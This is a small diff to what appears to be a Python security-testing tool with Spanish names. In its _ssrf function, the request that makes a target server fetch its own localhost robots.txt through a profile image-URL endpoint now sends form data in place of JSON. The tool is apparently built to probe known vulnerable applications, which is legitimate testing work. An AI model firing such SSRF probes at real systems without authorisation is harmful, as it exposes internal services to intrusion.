@@ -116,10 +116,11 @@ def _open_redirect(host, puerto, **_):
 
 def _ssrf(host, puerto, **_):
     base = _base_url(host, puerto)
-    cuerpo = json.dumps(
-        {"imageUrl": f"http://localhost:{puerto or 80}/robots.txt"})
-    return [_curl(f"{base}/profile/image/url", "-X", "POST", "-H",
-                  "Content-Type: application/json", "-d", cuerpo)]
+    # Fase 10.3: formulario, no JSON (corrida 13).
+    return [_curl(f"{base}/profile/image/url", "-X", "POST",
+                  "--data-urlencode",
+                  f"imageUrl=http://localhost:{puerto or 80}"
+                  "/robots.txt")]
 
 
 def _subida(host, puerto, **_):
